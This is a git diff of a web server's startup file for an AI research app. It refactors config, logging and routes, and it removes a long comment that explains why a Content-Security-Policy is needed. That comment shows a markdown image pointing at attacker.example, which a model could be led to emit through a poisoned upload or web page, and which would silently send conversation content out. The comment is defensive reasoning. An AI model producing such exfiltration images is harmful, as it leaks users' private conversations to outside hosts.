@@ -25,7 +25,6 @@ import { authRouter } from './routes/auth.ts'
 import { adminRouter } from './routes/admin.ts'
 import { usersRouter } from './routes/users.ts'
 import { memoriesRouter } from './routes/memories.ts'
-import { imagesRouter } from './routes/images.ts'
 import { templatesRouter } from './routes/templates.ts'
 import { monitorsRouter } from './routes/monitors.ts'
 import { feedsRouter } from './routes/feeds.ts'
@@ -35,51 +34,26 @@ import { runDream } from './lib/memory/index.ts'
 import { runDueMonitors } from './lib/monitor-runner.ts'
 import { validateConfig, checkEmbeddingDimensions, checkAttachmentBudget } from './lib/config-check.ts'
 import { purgeOrphanVectors } from './lib/vector-cleanup.ts'
+import { pruneTraces } from './lib/feedback.ts'
 import { reindexNotes, simplifyNoteCitations } from './lib/files/notes.ts'
 import { reembedMissingVectors } from './lib/reembed.ts'
 import { describeModels, modelTarget, EMBED_BATCH_CHARS, EMBED_MAX_INPUT_CHARS } from './lib/llm.ts'
 
+import { cspFromEnv, corsOriginFromEnv } from './lib/security-headers.ts'
 import { IMAGE_API, IMAGE_STEPS, imageStorageDir, imageUrlsIn, purgeOrphanImages } from './lib/image-store.ts'
+import { log } from './lib/log.ts'
+import { config, envString } from './lib/config.ts'
+import { searxngUrl } from './lib/search/providers/searxng.ts'
 
 const app = new Hono<AppEnv>()
 
-app.use('*', logger())
+app.use('*', logger((message, ...rest) => log.info(message, ...rest)))
 // HSTS is left to the proxy that terminates TLS.
 app.use('*', secureHeaders({ xFrameOptions: 'DENY', referrerPolicy: 'strict-origin-when-cross-origin', strictTransportSecurity: false }))
 
-/** The directive that matters is `img-src`.
- *
- *  An assistant answer containing `![](https://attacker.example/?d=<context>)` is rendered as a
- *  plain `<img src>` by the markdown renderer, so the browser fetches it the moment the answer
- *  appears: no tool call, nothing in the progress log, and `url-guard.ts` never involved — that
- *  guard is server-side and blocks the *inward* direction (SSRF). Restricting images to our own
- *  origin is the only thing that closes it, and a model can be talked into emitting such an image
- *  by content it reads (a poisoned upload or web page), not only by being maliciously trained.
- *
- *  Applied by the app rather than left to a reverse proxy so it also covers direct-port
- *  deployments, and so it can be regression-tested. Verified against the built client: the service
- *  worker registers from an external /registerSW.js (no inline script), KaTeX and
- *  react-syntax-highlighter need inline *styles* only, and nothing loads from a third-party origin.
- *  `unsafe-inline` for styles does not reopen the hole — CSS `url()` image loads are governed by
- *  img-src and @font-face by font-src. Dev is unaffected: Vite serves the page there. */
-const DEFAULT_CSP = [
-  "default-src 'self'",
-  "script-src 'self'",
-  "style-src 'self' 'unsafe-inline'",
-  "img-src 'self' data: blob:",
-  "font-src 'self' data:",
-  "connect-src 'self'",
-  "worker-src 'self'",
-  "object-src 'none'",
-  "base-uri 'self'",
-  "form-action 'self'",
-  "frame-ancestors 'none'",
-].join('; ')
-
-// Full replacement for deployments that legitimately load remote assets. Empty string disables.
-const CSP = process.env.CONTENT_SECURITY_POLICY ?? DEFAULT_CSP
+const CSP = cspFromEnv(config.contentSecurityPolicy)
 if (!CSP) {
-  console.warn('[csp] Content-Security-Policy disabled — an answer containing a remote markdown image can silently send conversation content to that host.')
+  log.warn('[csp] Content-Security-Policy disabled (CONTENT_SECURITY_POLICY=off) — an answer containing a remote markdown image can silently send conversation content to that host.')
 } else {
   // Set after next(), matching secureHeaders above: the response object exists by then.
   app.use('*', async (c, next) => {
@@ -89,11 +63,9 @@ if (!CSP) {
 }
 
 // The client is always same-origin (Hono serves it in production, Vite proxies /api in dev),
-// so CORS is off unless a cross-origin caller is explicitly configured.
-const ALLOWED_ORIGIN = process.env.ALLOWED_ORIGIN
-if (ALLOWED_ORIGIN === '*') {
-  console.warn('[cors] ALLOWED_ORIGIN=* allows any site to call this API. Set it to your own origin, or leave it unset for same-origin only.')
-}
+// so CORS is off unless a cross-origin caller is explicitly configured. `*` is refused
+// (config-check.ts warns about it).
+const ALLOWED_ORIGIN = corsOriginFromEnv(config.allowedOrigin)
 if (ALLOWED_ORIGIN) app.use('/api/*', cors({ origin: ALLOWED_ORIGIN, credentials: true }))
 
 // Bun's own cap is 128 MB. Pasted text and attachments sent as text can be large, hence 10 MB
@@ -111,7 +83,6 @@ app.route('/api/spaces', spacesRouter)
 app.route('/api/spaces', memoriesRouter)
 app.route('/api/admin', adminRouter)
 app.route('/api/users', usersRouter)
-app.route('/api/images', imagesRouter)
 app.route('/api/templates', templatesRouter)
 app.route('/api/monitors', monitorsRouter)
 app.route('/api/feeds', feedsRouter)
@@ -140,18 +111,19 @@ app.get('/images/:userId/:filename', authMiddleware, async (c) => {
 app.use('*', serveStatic({ root: './dist/client' }))
 app.get('*', serveStatic({ path: './dist/client/index.html' }))
 
-const PORT = parseInt(process.env.PORT ?? '3000')
-console.log(`queriocity listening on http://localhost:${PORT}`)
+const PORT = config.port
+log.info(`queriocity listening on http://localhost:${PORT}`)
 for (const t of describeModels()) {
   const embedInfo = t.role === 'embed'
-    ? `  dims=${process.env.EMBED_DIMENSIONS ?? '1536'}  ctx=${t.contextTokens}tok → ${EMBED_BATCH_CHARS}c/request, ${EMBED_MAX_INPUT_CHARS}c/vector`
+    ? `  dims=${config.embedDimensions}  ctx=${t.contextTokens}tok → ${EMBED_BATCH_CHARS}c/request, ${EMBED_MAX_INPUT_CHARS}c/vector`
     : ''
-  console.log(`  ${t.role}:${' '.repeat(Math.max(1, 7 - t.role.length))}${t.provider}  ${t.baseURL}  model=${t.model}${embedInfo}`)
+  log.info(`  ${t.role}:${' '.repeat(Math.max(1, 7 - t.role.length))}${t.provider}  ${t.baseURL}  model=${t.model}${embedInfo}`)
 }
-console.log(`  searxng: ${process.env.SEARXNG_URL ?? 'http://localhost:4000'}`)
-if (process.env.IMAGE_BASE_URL) {
+log.info(`  searxng: ${searxngUrl()}`)
+const imageBaseUrl = envString('IMAGE_BASE_URL')
+if (imageBaseUrl) {
   const imageDir = imageStorageDir()
-  console.log(`  image:  ${process.env.IMAGE_BASE_URL}  api=${IMAGE_API}  model=${process.env.IMAGE_MODEL ?? 'default'}  steps=${IMAGE_STEPS.draft}/${IMAGE_STEPS.balanced}/${IMAGE_STEPS.high}  storage=${imageDir}`)
+  log.info(`  image:  ${imageBaseUrl}  api=${IMAGE_API}  model=${envString('IMAGE_MODEL') ?? 'default'}  steps=${IMAGE_STEPS.draft}/${IMAGE_STEPS.balanced}/${IMAGE_STEPS.high}  storage=${imageDir}`)
 }
 
 function shutdown() {
@@ -162,22 +134,21 @@ process.on('SIGTERM', shutdown)
 process.on('SIGINT', shutdown)
 
 async function preflight() {
-  const searxngUrl = process.env.SEARXNG_URL ?? 'http://localhost:4000'
   try {
-    const res = await fetch(`${searxngUrl}/healthz`, { signal: AbortSignal.timeout(3000) })
-    if (res.ok) console.log(`  [preflight] searxng OK`)
-    else console.warn(`  [preflight] searxng returned ${res.status} — search may not work`)
+    const res = await fetch(`${searxngUrl()}/healthz`, { signal: AbortSignal.timeout(3000) })
+    if (res.ok) log.info(`  [preflight] searxng OK`)
+    else log.warn(`  [preflight] searxng returned ${res.status} — search may not work`)
   } catch {
-    console.warn(`  [preflight] searxng unreachable at ${searxngUrl} — search will fail`)
+    log.warn(`  [preflight] searxng unreachable at ${searxngUrl()} — search will fail`)
   }
 
   const chatBase = modelTarget('chat').baseURL
   try {
     const res = await fetch(chatBase, { signal: AbortSignal.timeout(3000) })
-    if (res.status < 500) console.log(`  [preflight] chat LLM OK`)
-    else console.warn(`  [preflight] chat LLM at ${chatBase} returned ${res.status}`)
+    if (res.status < 500) log.info(`  [preflight] chat LLM OK`)
+    else log.warn(`  [preflight] chat LLM at ${chatBase} returned ${res.status}`)
   } catch {
-    console.warn(`  [preflight] chat LLM unreachable at ${chatBase} — chat will fail`)
+    log.warn(`  [preflight] chat LLM unreachable at ${chatBase} — chat will fail`)
   }
 
   await checkEmbeddingDimensions()
@@ -197,7 +168,7 @@ purgeOrphanVectors()
 // each strand one with nothing left pointing at it — and unlike the vectors, nothing scans them,
 // so they simply accumulate. Referenced URLs come from the messages themselves rather than a
 // separate index, which is the only source that cannot drift.
-sweepOrphanImages().catch(e => console.error('[image] orphan sweep failed:', e))
+sweepOrphanImages().catch(e => log.error('[image] orphan sweep failed:', e))
 
 async function sweepOrphanImages(): Promise<void> {
   // Only rows that can hold an image link, rather than every message in the database in memory.
@@ -210,7 +181,7 @@ async function sweepOrphanImages(): Promise<void> {
 // no re-chunking, and no resource deleted. Run in the background rather than on the startup path:
 // a large corpus takes a while, and degraded retrieval is far better than a server that will not
 // serve. reindexNotes covers the one case this cannot, a note whose chunk text was never written.
-rebuildEmbeddings().catch(e => console.error('[reembed] failed:', e))
+rebuildEmbeddings().catch(e => log.error('[reembed] failed:', e))
 
 async function rebuildEmbeddings(): Promise<void> {
   await reembedMissingVectors()
@@ -223,8 +194,19 @@ async function rebuildEmbeddings(): Promise<void> {
 
 preflight().catch(() => {})
 
+// Unrated research traces expire after TRACE_RETENTION_DAYS (lib/feedback.ts); an indexed delete,
+// cheap enough to run on every tick rather than tracking when it last ran.
+const pruneExpiredTraces = () => {
+  try {
+    const n = pruneTraces()
+    if (n) log.info(`  [feedback] pruned ${n} unrated research trace${n === 1 ? '' : 's'}`)
+  } catch (e) { log.error('[feedback] trace prune failed:', e) }
+}
+pruneExpiredTraces()
+
 setInterval(async () => {
-  runDueMonitors().catch(e => console.error('[monitors] run failed:', e))
+  runDueMonitors().catch(e => log.error('[monitors] run failed:', e))
+  pruneExpiredTraces()
 
   const hour = await getNumberSetting('dream_hour', -1)
   if (hour < 0) return
@@ -234,8 +216,8 @@ setInterval(async () => {
   const lastRun = await getAppSetting('dream_last_run', '')
   if (lastRun === todayKey) return
   await setAppSetting('dream_last_run', todayKey)
-  console.log(`  [dream] starting nightly compaction`)
-  runDream().catch(e => console.error('[dream] failed:', e))
+  log.info(`  [dream] starting nightly compaction`)
+  runDream().catch(e => log.error('[dream] failed:', e))
 }, 5 * 60 * 1000)
 
 export default { port: PORT, fetch: app.fetch, idleTimeout: 255 }
